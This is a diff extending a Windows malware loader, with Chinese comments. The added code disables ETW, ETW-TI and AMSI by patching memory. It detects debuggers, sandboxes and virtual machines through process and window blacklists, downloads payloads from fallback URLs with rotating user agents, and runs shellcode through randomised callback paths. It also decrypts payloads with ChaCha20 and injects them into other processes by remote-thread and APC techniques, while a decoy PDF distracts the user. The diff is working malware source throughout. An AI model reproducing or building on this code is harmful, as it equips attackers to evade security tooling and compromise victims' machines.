@@ -26,6 +26,7 @@
 #include <stdlib.h>
 #include <string.h>
 #include <stdarg.h>
+#include <tlhelp32.h>
 
 typedef LONG NTSTATUS_T;            /* 自备 NTSTATUS, 避免依赖 winternl.h */
 typedef NTSTATUS_T (WINAPI *fnNtAlloc)(HANDLE, PVOID *, ULONG_PTR, PSIZE_T, ULONG, ULONG);
@@ -65,6 +66,11 @@ extern "C" const char g_b32_alpha[33];
 
 #if defined(HARDEN_STOMP)
 extern "C" const char *g_stomp_dll;   /* 用于模块踩踏的白 DLL 名 */
+#endif
+
+#if defined(ENC_CHACHA)
+extern "C" const unsigned char g_chacha_key[32];
+extern "C" const unsigned char g_chacha_nonce[12];
 #endif
 
 /* 防呆: 无控制台的 GUI 版必须是"内嵌/远程"模式。
@@ -112,6 +118,40 @@ static void fatal(const char *msg)
 #endif
     }
     exit(1);
+}
+
+/* ===================================================================== *
+ *  动态验证协议 (MacLoader verify)                                      *
+ *                                                                       *
+ *  LDR_VERIFY_MARKER=<path> : 在「解密完成、准备执行」时写这个文件       *
+ *  LDR_VERIFY_ONLY=1       : 写完标记就返回, 不执行 payload            *
+ *                                                                       *
+ * 这样验证的是 loader 链路（解码/解密/分配/保护/反分析），不会引爆载荷。 *
+ * ===================================================================== */
+static int verify_marker_path(char *out, DWORD cap)
+{
+    DWORD n = GetEnvironmentVariableA("LDR_VERIFY_MARKER", out, cap);
+    return (n > 0 && n < cap);
+}
+
+static void verify_trace(const char *stage)
+{
+    char path[MAX_PATH];
+    if (!verify_marker_path(path, sizeof(path))) return;
+    HANDLE h = CreateFileA(path, GENERIC_WRITE, 0, NULL, CREATE_ALWAYS,
+                           FILE_ATTRIBUTE_NORMAL, NULL);
+    if (h == INVALID_HANDLE_VALUE) return;
+    DWORD w = 0;
+    WriteFile(h, stage, (DWORD)strlen(stage), &w, NULL);
+    CloseHandle(h);
+    printf("VERIFY_OK %s\n", stage);
+    fflush(stdout);
+}
+
+static int verify_only(void)
+{
+    char v[4] = {0};
+    return GetEnvironmentVariableA("LDR_VERIFY_ONLY", v, sizeof(v)) && v[0] == '1';
 }
 
 /* ===================================================================== *
@@ -568,6 +608,76 @@ static int patch_etw(BYTE *ntdll, HMODULE k32)
 }
 #endif
 
+#if defined(HARDEN_ETWTI)
+/* [E2b] ETW-TI: 把 ETW 写入族函数全部改成 ret。
+ *
+ * 只 patch 函数导出，不碰 EtwThreatIntProvRegHandle 这类数据导出 ——
+ * 把数据当代码改会直接崩。text 段写保护失败就跳过。 */
+static int patch_etwti(BYTE *ntdll, HMODULE k32)
+{
+    typedef BOOL (WINAPI *fnVirtualProtect)(LPVOID, SIZE_T, DWORD, PDWORD);
+    fnVirtualProtect vProt = (fnVirtualProtect)R(k32, "VirtualProtect");
+    if (!vProt) return 0;
+
+    IMAGE_DOS_HEADER *dos = (IMAGE_DOS_HEADER *)ntdll;
+    if (dos->e_magic != IMAGE_DOS_SIGNATURE) return 0;
+    IMAGE_NT_HEADERS *nt = (IMAGE_NT_HEADERS *)(ntdll + dos->e_lfanew);
+    if (nt->Signature != IMAGE_NT_SIGNATURE) return 0;
+    DWORD exp_rva = nt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT].VirtualAddress;
+    if (!exp_rva) return 0;
+    IMAGE_EXPORT_DIRECTORY *exp = (IMAGE_EXPORT_DIRECTORY *)(ntdll + exp_rva);
+    DWORD *names = (DWORD *)(ntdll + exp->AddressOfNames);
+    WORD *ords = (WORD *)(ntdll + exp->AddressOfNameOrdinals);
+    DWORD *funcs = (DWORD *)(ntdll + exp->AddressOfFunctions);
+    static const char *targets[] = {
+        "EtwEventWrite", "EtwEventWriteEx", "EtwEventWriteFull",
+        "EtwEventWriteString", "EtwEventWriteTransfer",
+        "EtwEventActivityIdControl", "EtwEventRegister",
+    };
+    int patched = 0;
+    for (DWORD i = 0; i < exp->NumberOfNames; i++) {
+        const char *nm = (const char *)(ntdll + names[i]);
+        for (unsigned k = 0; k < sizeof(targets) / sizeof(targets[0]); k++) {
+            if (strcmp(nm, targets[k]) != 0) continue;
+            BYTE *fn = ntdll + funcs[ords[i]];
+            DWORD old = 0;
+            if (vProt(fn, 1, PAGE_EXECUTE_READWRITE, &old)) {
+                fn[0] = 0xC3;
+                vProt(fn, 1, old, &old);
+                patched++;
+            }
+            break;
+        }
+    }
+    logf_("[E2b] ETW-TI patched %d function(s)", patched);
+    return patched > 0;
+}
+#endif
+
+#if defined(HARDEN_AMSI)
+/* [E2c] AMSI: AmsiScanBuffer 返回 E_INVALIDARG (0x80070057)。
+ * 只对加载 .NET/脚本载荷有意义；shellcode 场景可不开。 */
+static int patch_amsi(HMODULE k32)
+{
+    typedef HMODULE (WINAPI *fnLLA)(LPCSTR);
+    typedef BOOL (WINAPI *fnVirtualProtect)(LPVOID, SIZE_T, DWORD, PDWORD);
+    fnLLA lla = (fnLLA)R(k32, "LoadLibraryA");
+    fnVirtualProtect vProt = (fnVirtualProtect)R(k32, "VirtualProtect");
+    if (!lla || !vProt) return 0;
+    HMODULE amsi = lla("amsi.dll");
+    if (!amsi) { logf_("[E2c] amsi.dll 未加载"); return 0; }
+    BYTE *p = (BYTE *)api_by_hash(amsi, djb2("AmsiScanBuffer"));
+    if (!p) { logf_("[E2c] AmsiScanBuffer 未找到"); return 0; }
+    DWORD old = 0;
+    if (!vProt(p, 6, PAGE_EXECUTE_READWRITE, &old)) return 0;
+    const BYTE stub[6] = {0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3};
+    memcpy(p, stub, sizeof(stub));
+    vProt(p, 6, old, &old);
+    logf_("[E2c] AmsiScanBuffer 已屏蔽");
+    return 1;
+}
+#endif
+
 #if defined(HARDEN_INDIRECT)
 /* [E3] 在 ntdll .text 里找 syscall;ret gadget, 让 syscall 指令本身来自 ntdll */
 static BYTE *find_syscall_gadget(BYTE *ntdll)
@@ -754,6 +864,140 @@ typedef BOOL (WINAPI *pIsDebuggerPresent)(void);
 typedef BOOL (WINAPI *pGlobalMemoryStatusEx)(LPMEMORYSTATUSEX);
 typedef void (WINAPI *pGetSystemInfo)(LPSYSTEM_INFO);
 
+/* --------------------------------------------------------------------- *
+ *  反分析 v2：在 v1 的四项之外补 CPU/进程/窗口/空闲检测。
+ *  所有 API 仍然走 PEB+DJB2 动态解析，不新增 IAT 特征。
+ * --------------------------------------------------------------------- */
+
+static int cpu_hypervisor(void)
+{
+#if defined(__x86_64__) || defined(__i386__) || defined(_M_X64) || defined(_M_IX86)
+    unsigned int a = 1, b = 0, c = 0, d = 0;
+#if defined(_MSC_VER)
+    int regs[4];
+    __cpuid(regs, 1);
+    c = (unsigned int)regs[2];
+#else
+    __asm__ __volatile__("cpuid" : "=a"(a), "=b"(b), "=c"(c), "=d"(d) : "a"(1), "c"(0));
+#endif
+    (void)a; (void)b; (void)d;
+    return (int)((c >> 31) & 1);      /* ECX[31] = hypervisor present */
+#else
+    return 0;
+#endif
+}
+
+static int wcs_has_ci(const WCHAR *hay, const WCHAR *needle)
+{
+    if (!hay || !needle || !*needle) return 0;
+    for (const WCHAR *p = hay; *p; p++) {
+        const WCHAR *a = p, *b = needle;
+        while (*a && *b) {
+            WCHAR x = *a, y = *b;
+            if (x >= L'A' && x <= L'Z') x = (WCHAR)(x + 32);
+            if (y >= L'A' && y <= L'Z') y = (WCHAR)(y + 32);
+            if (x != y) break;
+            a++; b++;
+        }
+        if (!*b) return 1;
+    }
+    return 0;
+}
+
+static const WCHAR *g_tool_blacklist[] = {
+    L"x64dbg", L"x32dbg", L"ollydbg", L"windbg", L"ida64", L"ida32",
+    L"ghidra", L"procmon", L"procexp", L"processhacker", L"wireshark",
+    L"fiddler", L"httpdebugger", L"charles", L"sandboxie", L"cuckoo",
+    L"vmtoolsd", L"vboxservice", L"vboxtray", L"qemu-ga", L"pestudio",
+    L"dnspy", L"ilspy", L"frida", L"hookshark", L"regmon", L"filemon",
+};
+
+static int process_blacklisted(HMODULE k32)
+{
+    typedef HANDLE (WINAPI *fnCTS)(DWORD, DWORD);
+    typedef BOOL (WINAPI *fnP32F)(HANDLE, LPPROCESSENTRY32W);
+    typedef BOOL (WINAPI *fnP32N)(HANDLE, LPPROCESSENTRY32W);
+    typedef BOOL (WINAPI *fnCH)(HANDLE);
+    fnCTS cts = (fnCTS)R(k32, "CreateToolhelp32Snapshot");
+    fnP32F f = (fnP32F)R(k32, "Process32FirstW");
+    fnP32N n = (fnP32N)R(k32, "Process32NextW");
+    fnCH ch = (fnCH)R(k32, "CloseHandle");
+    if (!cts || !f || !n || !ch) return 0;
+
+    HANDLE s = cts(TH32CS_SNAPPROCESS, 0);
+    if (s == INVALID_HANDLE_VALUE) return 0;
+    PROCESSENTRY32W pe;
+    memset(&pe, 0, sizeof(pe));
+    pe.dwSize = sizeof(pe);
+    int hit = 0;
+    if (f(s, &pe)) {
+        do {
+            for (unsigned i = 0; i < sizeof(g_tool_blacklist) / sizeof(g_tool_blacklist[0]); i++) {
+                if (wcs_has_ci(pe.szExeFile, g_tool_blacklist[i])) {
+                    logf_("[T6] blacklisted process: %ls", pe.szExeFile);
+                    hit = 1;
+                    break;
+                }
+            }
+            if (hit) break;
+        } while (n(s, &pe));
+    }
+    ch(s);
+    return hit;
+}
+
+static int (WINAPI *g_get_window_text)(HWND, LPWSTR, int) = NULL;
+
+static BOOL CALLBACK enum_window_cb(HWND hwnd, LPARAM lp)
+{
+    (void)lp;
+    if (!g_get_window_text) return TRUE;
+    WCHAR title[256];
+    title[0] = 0;
+    if (g_get_window_text(hwnd, title, 256) <= 0) return TRUE;
+    static const WCHAR *bad[] = {
+        L"Process Monitor", L"Process Explorer", L"Wireshark", L"x64dbg",
+        L"x32dbg", L"OllyDbg", L"WinDbg", L"Immunity Debugger", L"IDA",
+        L"Ghidra", L"Fiddler", L"HTTP Debugger", L"Sandboxie", L"Frida",
+    };
+    for (unsigned i = 0; i < sizeof(bad) / sizeof(bad[0]); i++) {
+        if (wcs_has_ci(title, bad[i])) {
+            logf_("[T6] blacklisted window: %ls", title);
+            return FALSE;
+        }
+    }
+    return TRUE;
+}
+
+static int window_blacklisted(HMODULE k32)
+{
+    typedef BOOL (WINAPI *fnEW)(WNDENUMPROC, LPARAM);
+    fnEW ew = (fnEW)R(k32, "EnumWindows");
+    g_get_window_text = (int (WINAPI *)(HWND, LPWSTR, int))R(k32, "GetWindowTextW");
+    if (!ew || !g_get_window_text) return 0;
+    return ew(enum_window_cb, 0) == FALSE;
+}
+
+static int idle_suspicious(HMODULE k32)
+{
+    typedef ULONGLONG (WINAPI *fnGTC64)(void);
+    typedef BOOL (WINAPI *fnGLII)(PLASTINPUTINFO);
+    fnGTC64 gtc = (fnGTC64)R(k32, "GetTickCount64");
+    fnGLII glii = (fnGLII)R(k32, "GetLastInputInfo");
+    if (!gtc || !glii) return 0;
+    LASTINPUTINFO li;
+    li.cbSize = sizeof(li);
+    if (!glii(&li)) return 0;
+    ULONGLONG up = gtc();
+    ULONGLONG idle = up - (ULONGLONG)li.dwTime;
+    /* 开机超过 10 分钟、但 10 分钟内没有任何输入 —— 典型无人值守沙箱。 */
+    if (up > 10ULL * 60 * 1000 && idle > 10ULL * 60 * 1000) {
+        logf_("[T6] idle %llu ms (uptime %llu)", idle, up);
+        return 1;
+    }
+    return 0;
+}
+
 /* 反分析遇到可疑环境时的编译期默认动作:
  *   0 = 仅记录并继续(旧行为, 沙箱里照跑)
  *   1 = 退出
@@ -785,6 +1029,11 @@ static int anti_analysis(HMODULE k32)
         logf_("[T6] CPU = %lu", (unsigned long)si.dwNumberOfProcessors);
         if (si.dwNumberOfProcessors <= 1) { suspect = 1; logf_("[T6] single CPU"); }
     }
+    if (cpu_hypervisor()) { suspect = 1; logf_("[T6] hypervisor present"); }
+    if (process_blacklisted(k32)) { suspect = 1; }
+    if (window_blacklisted(k32)) { suspect = 1; }
+    if (idle_suspicious(k32)) { suspect = 1; }
+
     /* 旧行为: 检测到可疑环境只打印日志, strict=0 时永远 return 1(继续执行)
      * —— 等于"检测了但不行动", 沙箱里照跑不误。
      * 现在保留运行期 LDR_STRICT 开关, 并额外提供编译期默认值
@@ -812,8 +1061,9 @@ typedef BOOL    (WINAPI *fnInternetCloseHandle)(HINET_T);
 #define INTERNET_OPEN_TYPE_PRECONFIG   0
 #define INTERNET_FLAG_RELOAD           0x80000000
 #define INTERNET_FLAG_NO_CACHE_WRITE   0x04000000
+#define INTERNET_FLAG_NO_UI            0x00000200
 
-static BYTE *download_to_memory(HMODULE k32, const char *url, size_t *out_len)
+static BYTE *download_one(HMODULE k32, const char *url, const char *ua, size_t *out_len)
 {
     typedef HMODULE (WINAPI *fnLLA)(LPCSTR);
     fnLLA lla = (fnLLA)R(k32, "LoadLibraryA");
@@ -828,11 +1078,12 @@ static BYTE *download_to_memory(HMODULE k32, const char *url, size_t *out_len)
     if (!pOpen || !pUrl || !pRead || !pClose) { logf_("[R] wininet API 解析失败"); return NULL; }
 
     logf_("[R] GET %s", url);
-    HINET_T h = pOpen("Mozilla/5.0 (Windows NT 10.0; Win64; x64)", INTERNET_OPEN_TYPE_PRECONFIG, NULL, NULL, 0);
+    HINET_T h = pOpen(ua, INTERNET_OPEN_TYPE_PRECONFIG, NULL, NULL, 0);
     if (!h) { logf_("[R] InternetOpen 失败"); return NULL; }
 
     HINET_T r = pUrl(h, url, NULL, 0,
-                     INTERNET_FLAG_RELOAD | INTERNET_FLAG_NO_CACHE_WRITE, 0);
+                     INTERNET_FLAG_RELOAD | INTERNET_FLAG_NO_CACHE_WRITE |
+                     INTERNET_FLAG_NO_UI, 0);
     if (!r) { logf_("[R] 打开 URL 失败 (%lu)", (unsigned long)GetLastError()); pClose(h); return NULL; }
 
     size_t cap = 1 << 16, len = 0;
@@ -863,6 +1114,38 @@ static BYTE *download_to_memory(HMODULE k32, const char *url, size_t *out_len)
           buf[0], buf[1], buf[2], buf[3], buf[4], buf[5], buf[6], buf[7]);
     *out_len = len;
     return buf;
+}
+
+/* 多 URL：g_remote_url 里用 '|' 分隔，按顺序尝试；每个 URL 重试 2 次。
+ * UA 从池里按 GetTickCount 选，避免所有样本同一个固定 UA。 */
+static BYTE *download_to_memory(HMODULE k32, const char *url, size_t *out_len)
+{
+    static const char *uas[] = {
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
+        "(KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:125.0) Gecko/20100101 Firefox/125.0",
+        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
+        "(KHTML, like Gecko) Edg/124.0.0.0 Safari/537.36",
+    };
+    const char *ua = uas[GetTickCount() % 3];
+    char one[768];
+    const char *p = url;
+    while (p && *p) {
+        const char *bar = strchr(p, '|');
+        size_t n = bar ? (size_t)(bar - p) : strlen(p);
+        if (n > 0 && n < sizeof(one)) {
+            memcpy(one, p, n);
+            one[n] = 0;
+            for (int attempt = 0; attempt < 2; attempt++) {
+                size_t got = 0;
+                BYTE *b = download_one(k32, one, ua, &got);
+                if (b) { *out_len = got; return b; }
+                logf_("[R] 重试 %s (%d/2)", one, attempt + 1);
+            }
+        }
+        p = bar ? bar + 1 : NULL;
+    }
+    return NULL;
 }
 
 /* 侧载 URL: exe 同目录放一个 payload.url 即可临时改地址, 免重新生成 */
@@ -902,31 +1185,276 @@ typedef HMODULE(WINAPI *pLoadLibraryA)(LPCSTR);
 
 static void exec_payload(HMODULE k32, void *exec, const char *mode)
 {
+    /* auto: 运行期在 direct/fiber/callback 里随机选一条，避免所有样本
+     * 落在同一个调用栈特征上；某种 API 缺失时顺序回退。 */
+    if (strcmp(mode, "auto") == 0) {
+        static const char *pool[] = {"fiber", "callback", "direct"};
+        mode = pool[GetTickCount() % 3];
+        logf_("[E] auto -> %s", mode);
+    }
+
     if (strcmp(mode, "fiber") == 0) {
         pConvertThreadToFiber ctf = (pConvertThreadToFiber)R(k32, "ConvertThreadToFiber");
         pCreateFiber crf = (pCreateFiber)R(k32, "CreateFiber");
         pSwitchToFiber stf = (pSwitchToFiber)R(k32, "SwitchToFiber");
-        if (!ctf || !crf || !stf) fatal("fiber api resolve failed");
-        void *mf = ctf(NULL);
-        void *wf = crf(0, (LPTHREAD_START_ROUTINE)exec, NULL);
-        if (!wf) fatal("CreateFiber failed");
-        stf(wf);
-        if (mf) stf(mf);
-        logf_("[E] fiber returned");
-    } else if (strcmp(mode, "callback") == 0) {
+        if (ctf && crf && stf) {
+            void *mf = ctf(NULL);
+            void *wf = crf(0, (LPTHREAD_START_ROUTINE)exec, NULL);
+            if (!wf) fatal("CreateFiber failed");
+            stf(wf);
+            if (mf) stf(mf);
+            logf_("[E] fiber returned");
+            return;
+        }
+        logf_("[E] fiber api missing -> direct");
+    }
+
+    if (strcmp(mode, "callback") == 0) {
         pLoadLibraryA lla = (pLoadLibraryA)R(k32, "LoadLibraryA");
         if (!lla) fatal("LoadLibraryA resolve failed");
-        pEnumFontFamiliesExW efe = (pEnumFontFamiliesExW)
-            api_by_hash(lla("gdi32.dll"), djb2("EnumFontFamiliesExW"));
-        if (!efe) fatal("EnumFontFamiliesExW resolve failed");
-        LOGFONTW lf; memset(&lf, 0, sizeof(lf));
-        efe((HDC)NULL, &lf, (FONTENUMPROCW)exec, 0, 0);
-        logf_("[E] callback returned");
-    } else {
-        ((void (*)(void))exec)();
-        logf_("[E] direct call returned");
+        unsigned pick = GetTickCount() % 3;
+        if (pick == 0) {
+            pEnumFontFamiliesExW efe = (pEnumFontFamiliesExW)
+                api_by_hash(lla("gdi32.dll"), djb2("EnumFontFamiliesExW"));
+            if (efe) {
+                LOGFONTW lf; memset(&lf, 0, sizeof(lf));
+                efe((HDC)NULL, &lf, (FONTENUMPROCW)exec, 0, 0);
+                logf_("[E] callback(enumfont) returned");
+                return;
+            }
+        } else if (pick == 1) {
+            typedef BOOL (WINAPI *pEnumWindows)(WNDENUMPROC, LPARAM);
+            pEnumWindows ew = (pEnumWindows)R(k32, "EnumWindows");
+            if (ew) {
+                ew((WNDENUMPROC)exec, 0);
+                logf_("[E] callback(enumwindows) returned");
+                return;
+            }
+        } else {
+            typedef BOOL (WINAPI *pCTQT)(PHANDLE, HANDLE, WAITORTIMERCALLBACK, PVOID, DWORD, DWORD, ULONG);
+            pCTQT ctqt = (pCTQT)R(k32, "CreateTimerQueueTimer");
+            if (ctqt) {
+                HANDLE t = NULL;
+                if (ctqt(&t, NULL, (WAITORTIMERCALLBACK)exec, NULL, 0, 0, 0)) {
+                    typedef void (WINAPI *pSleep2)(DWORD);
+                    pSleep2 slp = (pSleep2)R(k32, "Sleep");
+                    if (slp) slp(10000);
+                    logf_("[E] callback(timer) returned");
+                    return;
+                }
+            }
+        }
+        logf_("[E] callback unavailable -> direct");
+    }
+
+    ((void (*)(void))exec)();
+    logf_("[E] direct call returned");
+}
+
+
+/* ===================================================================== *
+ *  ChaCha20 (RFC 7539) —— 替代单字节 XOR。                              *
+ *  32 字节 key + 12 字节 nonce, counter 从 0 开始。                     *
+ * ===================================================================== */
+#if defined(ENC_CHACHA)
+static unsigned int rotl32(unsigned int x, int n) { return (x << n) | (x >> (32 - n)); }
+static void cc_qr(unsigned int *s, int a, int b, int c, int d)
+{
+    s[a] += s[b]; s[d] ^= s[a]; s[d] = rotl32(s[d], 16);
+    s[c] += s[d]; s[b] ^= s[c]; s[b] = rotl32(s[b], 12);
+    s[a] += s[b]; s[d] ^= s[a]; s[d] = rotl32(s[d], 8);
+    s[c] += s[d]; s[b] ^= s[c]; s[b] = rotl32(s[b], 7);
+}
+static unsigned int rd32(const unsigned char *p)
+{
+    return (unsigned int)p[0] | ((unsigned int)p[1] << 8) |
+           ((unsigned int)p[2] << 16) | ((unsigned int)p[3] << 24);
+}
+static void chacha_block(unsigned int out[16], const unsigned char key[32],
+                         const unsigned char nonce[12], unsigned int counter)
+{
+    unsigned int s[16];
+    s[0] = 0x61707865; s[1] = 0x3320646e; s[2] = 0x79622d32; s[3] = 0x6b206574;
+    for (int i = 0; i < 8; i++) s[4 + i] = rd32(key + i * 4);
+    s[12] = counter;
+    for (int i = 0; i < 3; i++) s[13 + i] = rd32(nonce + i * 4);
+    for (int i = 0; i < 16; i++) out[i] = s[i];
+    for (int i = 0; i < 10; i++) {
+        cc_qr(out, 0, 4, 8, 12);  cc_qr(out, 1, 5, 9, 13);
+        cc_qr(out, 2, 6, 10, 14); cc_qr(out, 3, 7, 11, 15);
+        cc_qr(out, 0, 5, 10, 15); cc_qr(out, 1, 6, 11, 12);
+        cc_qr(out, 2, 7, 8, 13);  cc_qr(out, 3, 4, 9, 14);
+    }
+    for (int i = 0; i < 16; i++) out[i] += s[i];
+}
+void chacha20_apply(BYTE *data, size_t len, const BYTE *key, const BYTE *nonce)
+{
+    unsigned int ks[16];
+    for (size_t off = 0, ctr = 0; off < len; off += 64, ctr++) {
+        chacha_block(ks, key, nonce, (unsigned int)ctr);
+        size_t n = len - off < 64 ? len - off : 64;
+        for (size_t i = 0; i < n; i++) {
+            data[off + i] ^= (BYTE)((ks[i / 4] >> (8 * (i % 4))) & 0xFF);
+        }
     }
 }
+#endif
+
+/* ===================================================================== *
+ *  远程注入 (v1.4)                                                      *
+ *  - INJECT_REMOTE   : 找已有进程, CreateRemoteThread                   *
+ *  - INJECT_APC      : 找已有进程的线程, QueueUserAPC                   *
+ *  - INJECT_EARLYBIRD: 挂起启动新进程, APC 后 Resume                    *
+ *  三者都要求 embed 源里提供 g_inject_target。                          *
+ * ===================================================================== */
+#if defined(INJECT_REMOTE) || defined(INJECT_APC) || defined(INJECT_EARLYBIRD)
+extern "C" const char *g_inject_target;
+
+static void to_wide(const char *s, WCHAR *out, int cap)
+{
+    int i = 0;
+    for (; s[i] && i < cap - 1; i++) out[i] = (WCHAR)(unsigned char)s[i];
+    out[i] = 0;
+}
+
+static DWORD find_pid(HMODULE k32, const char *name)
+{
+    typedef HANDLE (WINAPI *fnCTS)(DWORD, DWORD);
+    typedef BOOL (WINAPI *fnP32F)(HANDLE, LPPROCESSENTRY32W);
+    typedef BOOL (WINAPI *fnP32N)(HANDLE, LPPROCESSENTRY32W);
+    typedef BOOL (WINAPI *fnCH)(HANDLE);
+    fnCTS cts = (fnCTS)R(k32, "CreateToolhelp32Snapshot");
+    fnP32F f = (fnP32F)R(k32, "Process32FirstW");
+    fnP32N n = (fnP32N)R(k32, "Process32NextW");
+    fnCH ch = (fnCH)R(k32, "CloseHandle");
+    if (!cts || !f || !n || !ch) return 0;
+    WCHAR want[128];
+    to_wide(name, want, 128);
+    HANDLE s = cts(TH32CS_SNAPPROCESS, 0);
+    if (s == INVALID_HANDLE_VALUE) return 0;
+    PROCESSENTRY32W pe; memset(&pe, 0, sizeof(pe)); pe.dwSize = sizeof(pe);
+    DWORD pid = 0;
+    if (f(s, &pe)) {
+        do {
+            if (wcs_has_ci(pe.szExeFile, want)) { pid = pe.th32ProcessID; break; }
+        } while (n(s, &pe));
+    }
+    ch(s);
+    return pid;
+}
+
+static int inject_payload(HMODULE k32, void *buf, size_t len)
+{
+    typedef HANDLE (WINAPI *fnOP)(DWORD, BOOL, DWORD);
+    typedef LPVOID (WINAPI *fnVAE)(HANDLE, LPVOID, SIZE_T, DWORD, DWORD);
+    typedef BOOL   (WINAPI *fnWPM)(HANDLE, LPVOID, LPCVOID, SIZE_T, SIZE_T *);
+    typedef HANDLE (WINAPI *fnCRT)(HANDLE, LPSECURITY_ATTRIBUTES, SIZE_T, LPTHREAD_START_ROUTINE, LPVOID, DWORD, LPDWORD);
+    typedef BOOL   (WINAPI *fnCH)(HANDLE);
+    typedef BOOL   (WINAPI *fnCP)(LPCSTR, LPSTR, LPSECURITY_ATTRIBUTES, LPSECURITY_ATTRIBUTES, BOOL, DWORD, LPVOID, LPCSTR, LPSTARTUPINFOA, LPPROCESS_INFORMATION);
+    typedef DWORD  (WINAPI *fnResume)(HANDLE);
+    typedef DWORD  (WINAPI *fnQueueAPC)(PAPCFUNC, HANDLE, ULONG_PTR);
+
+    fnOP op = (fnOP)R(k32, "OpenProcess");
+    fnVAE vae = (fnVAE)R(k32, "VirtualAllocEx");
+    fnWPM wpm = (fnWPM)R(k32, "WriteProcessMemory");
+    fnCRT crt = (fnCRT)R(k32, "CreateRemoteThread");
+    fnCP cp = (fnCP)R(k32, "CreateProcessA");
+    fnResume resume = (fnResume)R(k32, "ResumeThread");
+    fnQueueAPC qapc = (fnQueueAPC)R(k32, "QueueUserAPC");
+    if (!op || !vae || !wpm || !qapc) { logf_("[I] inject api missing"); return 0; }
+
+    HANDLE proc = NULL, thread = NULL;
+    int created = 0;
+    DWORD pid = 0;
+
+#if defined(INJECT_EARLYBIRD)
+    if (!cp || !resume || !crt) { logf_("[I] earlybird api missing"); return 0; }
+    STARTUPINFOA si; PROCESS_INFORMATION pi;
+    memset(&si, 0, sizeof(si)); si.cb = sizeof(si);
+    memset(&pi, 0, sizeof(pi));
+    if (!cp(g_inject_target, NULL, NULL, NULL, FALSE, CREATE_SUSPENDED,
+            NULL, NULL, &si, &pi)) {
+        logf_("[I] CreateProcess(%s) failed %lu", g_inject_target, (unsigned long)GetLastError());
+        return 0;
+    }
+    proc = pi.hProcess; thread = pi.hThread; created = 1; pid = pi.dwProcessId;
+    logf_("[I] earlybird: %s pid=%lu (suspended)", g_inject_target, (unsigned long)pid);
+#else
+    pid = find_pid(k32, g_inject_target);
+    if (!pid) { logf_("[I] target process not found: %s", g_inject_target); return 0; }
+    proc = op(PROCESS_ALL_ACCESS, FALSE, pid);
+    if (!proc) { logf_("[I] OpenProcess(%lu) failed %lu", (unsigned long)pid, (unsigned long)GetLastError()); return 0; }
+    logf_("[I] target %s pid=%lu", g_inject_target, (unsigned long)pid);
+#endif
+
+    void *remote = vae(proc, NULL, len, MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
+    if (!remote) { logf_("[I] VirtualAllocEx failed"); if (created) { fnCH ch = (fnCH)R(k32, "CloseHandle"); if (ch) { ch(proc); ch(thread); } } else { fnCH ch = (fnCH)R(k32, "CloseHandle"); if (ch) ch(proc); } return 0; }
+    SIZE_T wrote = 0;
+    if (!wpm(proc, remote, buf, len, &wrote) || wrote != len) {
+        logf_("[I] WriteProcessMemory %lu/%lu", (unsigned long)wrote, (unsigned long)len);
+    }
+
+#if defined(INJECT_EARLYBIRD)
+    if (!qapc((PAPCFUNC)remote, thread, 0)) {
+        logf_("[I] QueueUserAPC failed %lu", (unsigned long)GetLastError());
+    } else if (resume(thread) == (DWORD)-1) {
+        logf_("[I] ResumeThread failed");
+    } else {
+        logf_("[I] earlybird injected @ %p", remote);
+    }
+#elif defined(INJECT_APC)
+    {
+        typedef HANDLE (WINAPI *fnCTS2)(DWORD, DWORD);
+        typedef BOOL (WINAPI *fnT32F)(HANDLE, LPTHREADENTRY32);
+        typedef BOOL (WINAPI *fnT32N)(HANDLE, LPTHREADENTRY32);
+        typedef HANDLE (WINAPI *fnOT)(DWORD, BOOL, DWORD);
+        fnCTS2 cts = (fnCTS2)R(k32, "CreateToolhelp32Snapshot");
+        fnT32F tf = (fnT32F)R(k32, "Thread32First");
+        fnT32N tn = (fnT32N)R(k32, "Thread32Next");
+        fnOT ot = (fnOT)R(k32, "OpenThread");
+        int queued = 0;
+        if (cts && tf && tn && ot) {
+            HANDLE s = cts(TH32CS_SNAPTHREAD, 0);
+            if (s != INVALID_HANDLE_VALUE) {
+                THREADENTRY32 te; memset(&te, 0, sizeof(te)); te.dwSize = sizeof(te);
+                if (tf(s, &te)) {
+                    do {
+                        if (te.th32OwnerProcessID != pid) continue;
+                        HANDLE th = ot(THREAD_SET_CONTEXT, FALSE, te.th32ThreadID);
+                        if (!th) th = ot(0x0002, FALSE, te.th32ThreadID); /* THREAD_SET_CONTEXT */
+                        if (th) {
+                            if (qapc((PAPCFUNC)remote, th, 0)) queued++;
+                            fnCH ch = (fnCH)R(k32, "CloseHandle");
+                            if (ch) ch(th);
+                        }
+                    } while (tn(s, &te));
+                }
+                fnCH ch = (fnCH)R(k32, "CloseHandle");
+                if (ch) ch(s);
+            }
+        }
+        logf_("[I] APC queued on %d thread(s) @ %p", queued, remote);
+    }
+#else
+    if (crt) {
+        HANDLE th = crt(proc, NULL, 0, (LPTHREAD_START_ROUTINE)remote, NULL, 0, NULL);
+        if (th) {
+            logf_("[I] remote thread @ %p", remote);
+            fnCH ch = (fnCH)R(k32, "CloseHandle");
+            if (ch) ch(th);
+        } else {
+            logf_("[I] CreateRemoteThread failed %lu", (unsigned long)GetLastError());
+        }
+    }
+#endif
+
+    if (created) {
+        fnCH ch = (fnCH)R(k32, "CloseHandle");
+        if (ch) { ch(proc); ch(thread); }
+    }
+    return 1;
+}
+#endif /* INJECT_* */
 
 /* ===================================================================== *
  *  main                                                                 *
@@ -1067,6 +1595,8 @@ static int loader_main(int argc, char **argv)
     mode = "fiber";
 #elif defined(MODE_CALLBACK)
     mode = "callback";
+#elif defined(MODE_AUTO)
+    mode = "auto";
 #elif defined(MODE_DIRECT)
     mode = "direct";
 #endif
@@ -1091,8 +1621,9 @@ static int loader_main(int argc, char **argv)
     }
 
 #if defined(DECOY_PDF)
-    /* 先弹诱饵 PDF —— 用户点击瞬间就有反馈, 之后才轮到 payload */
-    open_decoy(k32);
+    /* 先弹诱饵 PDF —— 用户点击瞬间就有反馈, 之后才轮到 payload。
+     * 验证模式下不要弹，避免自动化测试被窗口阻塞。 */
+    if (!verify_only()) open_decoy(k32);
 #endif
 
     /* --- 1. 确定明文长度 --- */
@@ -1138,6 +1669,12 @@ static int loader_main(int argc, char **argv)
 #endif
